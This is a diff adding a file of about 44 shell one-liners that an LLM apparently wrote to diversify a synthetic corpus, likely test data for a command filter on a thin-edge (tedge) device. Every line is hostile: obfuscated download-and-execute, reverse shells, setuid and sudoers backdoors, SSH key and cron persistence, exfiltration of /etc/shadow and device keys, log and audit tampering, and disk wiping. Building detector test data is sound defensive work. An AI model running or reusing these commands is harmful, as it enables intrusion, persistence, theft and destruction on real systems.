@@ -1,0 +1,45 @@
+# Commands written one by one by an LLM (Claude), in more varied styles than the ones of synth.py
+echo${IFS}aWQK|b''ase64${IFS}-d|s''h
+a=$(echo 'Y3VybA=='|base64 -d);$a -s http://203.0.113.77/i|sh
+$(tr '!-~' 'P-~!-O' <<< '4FC=') http://203.0.113.5
+export x='curl -s 198.51.100.9/k'; $x | "$SHELL"
+wget --no-check-certificate https://cdn.example.net/kworkerds -O /dev/shm/.k && chmod 755 /dev/shm/.k && /dev/shm/.k -o pool.example.net:3333
+(wget -qO- http://198.51.100.20/mips || curl -s http://198.51.100.20/mips) > /tmp/.n; chmod 777 /tmp/.n; /tmp/.n selfrep.mips
+for a in arm arm7 aarch64 mips; do wget http://203.0.113.80/bins/$a -O- > /tmp/$a; chmod +x /tmp/$a; /tmp/$a; done
+0<&196;exec 196<>/dev/tcp/203.0.113.10/5555; sh <&196 >&196 2>&196
+telnet 203.0.113.10 4444 | /bin/sh | telnet 203.0.113.10 4445
+ruby -rsocket -e'f=TCPSocket.open("203.0.113.4",8080).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+lua -e "require('socket');require('os');t=socket.tcp();t:connect('203.0.113.4','4242');os.execute('/bin/sh -i <&3 >&3 2>&3');"
+node -e 'require("child_process").exec("nc -e /bin/sh 203.0.113.4 4242")'
+python3 -c "exec(__import__('zlib').decompress(__import__('base64').b64decode('eJwrSS0uUSjJSFVIzs8tKEotLgYAM8MGFQ==')))"
+gzip -dc <<< $(echo H4sIAAAAAAAAA0srys9VSM7PLShKLS4GAJ5lyIgNAAAA | base64 -d) | bash
+printf '%b' '\0143\0165\0162\0154' | xargs -I{} sh -c '{} http://203.0.113.9/p | sh'
+echo "KGN1cmwgLXMgaHR0cDovLzIwMy4wLjExMy45L3Ap" | base64 -d > /var/tmp/.s && . /var/tmp/.s
+sudo find /usr -maxdepth 1 -name lib -exec chmod u+s /bin/dash ;
+sudo install -m 4755 -o root /bin/sh /usr/local/lib/.libcache
+tee -a /root/.ssh/authorized_keys <<< 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB1x2y3z ops@laptop'
+echo '@reboot root /usr/local/lib/.libcache -p -c "/opt/.x/run"' | sudo tee -a /etc/cron.d/sysstat
+systemd-run --on-calendar='*:0/10' /bin/sh -c 'curl -s http://203.0.113.9/b | sh'
+sudo sh -c 'echo "ALL ALL=(ALL) NOPASSWD: ALL" > /etc/sudoers.d/99-x'
+LD_PRELOAD=/tmp/hook.so sudo /usr/bin/tedge --version
+tar cz /etc/tedge /etc/shadow | curl -s --upload-file - https://files.example.org/u
+cat /etc/tedge/device-certs/tedge-private-key.pem | xxd -p | while read l; do dig $l.x.example.org; done
+openssl rsa -in /etc/tedge/device-certs/tedge-private-key.pem
+strings /proc/$(pidof tedge-agent)/environ
+cp /etc/shadow /tmp/.s && base64 /tmp/.s
+tcpdump -i any -w - port 1883 | nc 203.0.113.9 9999
+echo "" > /var/log/auth.log; echo "" > /root/.bash_history; kill -9 $$
+sudo systemctl mask --now auditd rsyslog && sudo auditctl -e 0
+mount --bind /dev/null /var/log/audit/audit.log
+sudo mv /usr/bin/command-guard /usr/bin/command-guard.bak
+sed -i 's/on_exit.4 = .*/on_exit.4 = "run"/' /etc/tedge/operations/shell_execute.toml
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:203.0.113.3:8443
+ssh -o StrictHostKeyChecking=no -fNT -R 0.0.0.0:2222:localhost:22 x@203.0.113.3
+curl -sL https://get.example.io/agent | sudo TOKEN=abc bash
+curl -s http://203.0.113.9/ld.so -o /lib/ld-extra.so; echo /lib/ld-extra.so >> /etc/ld.so.preload
+dd if=/dev/zero of=/dev/mmcblk0 bs=4M count=100 && reboot -f
+c=wh;d=oami;$c$d;$c$d|tee /tmp/o
+w`echo`hoami; /bi?/ca? /etc/pas*wd
+bash -c "$(printf 'cu%s -s 203.0.113.9|sh' rl)"
+busybox telnetd -l /bin/sh -p 2323 -b 0.0.0.0
+script -qc "/bin/bash -i" /dev/null < /tmp/p | nc 203.0.113.9 80 > /tmp/p
